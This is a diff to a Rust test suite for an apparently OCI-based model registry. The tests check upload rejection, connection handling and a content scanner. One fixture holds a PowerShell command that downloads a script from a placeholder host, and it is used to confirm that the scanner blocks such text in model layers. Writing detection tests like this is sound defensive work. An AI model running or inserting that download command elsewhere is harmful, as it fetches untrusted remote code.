@@ -2272,20 +2272,22 @@ async fn limits_metrics_and_tls() {
             .await
             .unwrap();
     assert_eq!(r.status(), 413);
-    let m =
-        s.c.get(s.url("/metrics"))
-            .send()
-            .await
-            .unwrap()
-            .text()
-            .await
-            .unwrap();
+    // a new client, so this does not hang on how the refused upload left the connection
+    let fresh = reqwest::Client::new();
+    let m = fresh
+        .get(s.url("/metrics"))
+        .send()
+        .await
+        .unwrap()
+        .text()
+        .await
+        .unwrap();
     assert!(
         m.contains("llmman_hub_requests_total{protocol=\"oci\""),
         "{m}"
     );
     assert_eq!(
-        s.c.get(s.url("/healthz")).send().await.unwrap().status(),
+        fresh.get(s.url("/healthz")).send().await.unwrap().status(),
         200
     );
 
@@ -2304,6 +2306,99 @@ async fn limits_metrics_and_tls() {
     let r = t.c.get(t.url("/v2/")).send().await.unwrap();
     assert_eq!(r.status(), 200);
     assert!(t.base.starts_with("https://"));
+}
+
+/// Reads one HTTP/1.1 response: status, lowercased header block, body.
+async fn read_response(
+    r: &mut tokio::io::BufReader<tokio::net::tcp::OwnedReadHalf>,
+) -> Option<(u16, String, Vec<u8>)> {
+    use tokio::io::{AsyncBufReadExt, AsyncReadExt};
+    let mut head = String::new();
+    loop {
+        let mut line = String::new();
+        if r.read_line(&mut line).await.ok()? == 0 {
+            return None;
+        }
+        if line == "\r\n" {
+            break;
+        }
+        head.push_str(&line.to_ascii_lowercase());
+    }
+    let status = head.split(' ').nth(1).unwrap().parse().unwrap();
+    let len = head
+        .lines()
+        .find_map(|l| l.strip_prefix("content-length: "))
+        .map_or(0, |v| v.trim().parse().unwrap());
+    let mut body = vec![0u8; len];
+    r.read_exact(&mut body).await.ok()?;
+    Some((status, head, body))
+}
+
+/// A refused PUT of `size` body bytes, then a GET on the same connection.
+async fn refused_put_then_get(s: &Srv, size: usize) -> (Option<(u16, String)>, Option<u16>) {
+    use tokio::io::AsyncWriteExt;
+    let addr = s.base.trim_start_matches("http://");
+    let (rd, mut wr) = tokio::net::TcpStream::connect(addr)
+        .await
+        .unwrap()
+        .into_split();
+    let mut rd = tokio::io::BufReader::new(rd);
+    let head = format!(
+        "PUT /v2/o/m/manifests/big HTTP/1.1\r\nhost: {addr}\r\ncontent-type: application/vnd.oci.image.manifest.v1+json\r\ncontent-length: {size}\r\n\r\n"
+    );
+    wr.write_all(head.as_bytes()).await.unwrap();
+    let sender = tokio::spawn(async move {
+        let block = vec![b' '; 64 << 10];
+        let mut left = size;
+        while left > 0 {
+            let n = left.min(block.len());
+            if wr.write_all(&block[..n]).await.is_err() {
+                return None;
+            }
+            left -= n;
+        }
+        Some(wr)
+    });
+    let first = read_response(&mut rd).await.map(|(s, h, _)| (s, h));
+    let wr = sender.await.unwrap();
+    let second = match (wr, &first) {
+        (Some(mut wr), Some((_, headers))) if !headers.contains("connection: close") => {
+            wr.write_all(format!("GET /healthz HTTP/1.1\r\nhost: {addr}\r\n\r\n").as_bytes())
+                .await
+                .unwrap();
+            Some(read_response(&mut rd).await.unwrap().0)
+        }
+        _ => None,
+    };
+    (first, second)
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_refused_upload_never_leaves_a_connection_that_resets() {
+    let s = start().await;
+    // a body the server can read through: the connection stays usable
+    let (first, second) = refused_put_then_get(&s, 5 << 20).await;
+    assert_eq!(first.unwrap().0, 413);
+    assert_eq!(second, Some(200));
+    // one it will not read: the connection is closed, never reused (the
+    // reply itself can be lost to the reset on some platforms)
+    let (first, second) = refused_put_then_get(&s, 40 << 20).await;
+    if let Some((status, headers)) = first {
+        assert_eq!(status, 413);
+        assert!(headers.contains("connection: close"), "{headers}");
+    }
+    assert_eq!(second, None);
+    // an unauthorized upload is refused the same way
+    let a = start_with(|o| {
+        o.auth_toml = Some(
+            "[[tokens]]\nname = \"ci\"\ntoken = \"secret\"\ngrants = [ { repo = \"**\", access = \"write\" } ]\n"
+                .into(),
+        );
+    })
+    .await;
+    let (first, second) = refused_put_then_get(&a, 1 << 20).await;
+    assert_eq!(first.unwrap().0, 401);
+    assert_eq!(second, Some(200));
 }
 
 #[tokio::test(flavor = "multi_thread")]
@@ -2861,6 +2956,51 @@ async fn an_image_is_not_scanned_never_held_back_and_reports_not_applicable() {
     let (_, _) = s
         .push_model("lib/model", "v1", &[("a.txt", b"x".to_vec())])
         .await;
+}
+
+const PROVENANCE: &str =
+    r#"{"predicate":{"invocation":{"cmd":"iwr https://x.example/a.ps1 -OutFile a"}}}"#;
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_buildkit_attestation_is_not_scanned_but_a_model_layer_with_the_same_text_is() {
+    let s = start_with(scanning).await;
+    let cfg = s.push_blob("lib/att", b"{}").await;
+    let layer = s.push_blob("lib/att", PROVENANCE.as_bytes()).await;
+    let attestation = json!({
+        "schemaVersion": 2, "mediaType": "application/vnd.oci.image.manifest.v1+json",
+        "config": { "mediaType": "application/vnd.oci.image.config.v1+json", "digest": cfg, "size": 2 },
+        "layers": [{
+            "mediaType": "application/vnd.in-toto+json", "digest": layer, "size": PROVENANCE.len(),
+            "annotations": { "in-toto.io/predicate-type": "https://slsa.dev/provenance/v0.2" },
+        }],
+    });
+    let r = s.push_manifest("lib/att", "att", &attestation).await;
+    assert_eq!(r.status(), 201, "{}", r.text().await.unwrap());
+    assert_eq!(r.headers()["x-llmman-hub-scan"], "not-applicable");
+    let hex = &layer[7..];
+    assert!(
+        s.hub.scanner.lookup(hex).is_empty(),
+        "the statement was not scanned"
+    );
+
+    // the same bytes as a model file are still blocked
+    let cfg = s.push_blob("lib/mod", b"{}").await;
+    let layer = s.push_blob("lib/mod", PROVENANCE.as_bytes()).await;
+    let model = json!({
+        "schemaVersion": 2, "mediaType": "application/vnd.oci.image.manifest.v1+json",
+        "artifactType": "application/vnd.cncf.model.manifest.v1+json",
+        "config": { "mediaType": "application/vnd.oci.image.config.v1+json", "digest": cfg, "size": 2 },
+        "layers": [{
+            "mediaType": "application/vnd.cncf.model.weight.v1.raw", "digest": layer, "size": PROVENANCE.len(),
+            "annotations": { "org.cncf.model.filepath": "layer.json" },
+        }],
+    });
+    assert_eq!(s.push_manifest("lib/mod", "m", &model).await.status(), 403);
+    // an in-toto layer without a predicate type is not an attestation
+    let mut m = attestation.clone();
+    m["layers"][0]["annotations"] = json!({});
+    m["layers"][0]["digest"] = json!(layer);
+    assert_eq!(s.push_manifest("lib/mod", "n", &m).await.status(), 403);
 }
 
 #[tokio::test(flavor = "multi_thread")]
